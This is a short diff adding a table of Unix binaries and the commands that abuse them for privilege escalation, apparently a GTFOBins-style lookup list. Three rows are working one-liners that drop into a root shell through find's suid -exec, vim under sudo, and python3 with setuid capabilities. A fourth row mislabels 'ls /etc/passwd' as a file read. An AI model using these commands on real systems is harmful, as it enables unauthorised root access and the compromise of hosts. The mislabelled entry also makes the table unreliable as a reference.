@@ -1,0 +1,5 @@
+# binary | function | command
+/usr/bin/find | suid | find . -exec /bin/sh -p \; -quit
+/usr/bin/vim | sudo | vim -c ':!/bin/sh'
+/usr/bin/python3 | capabilities | python3 -c 'import os; os.setuid(0); os.system("/bin/sh")'
+/usr/bin/ls | file-read | ls /etc/passwd
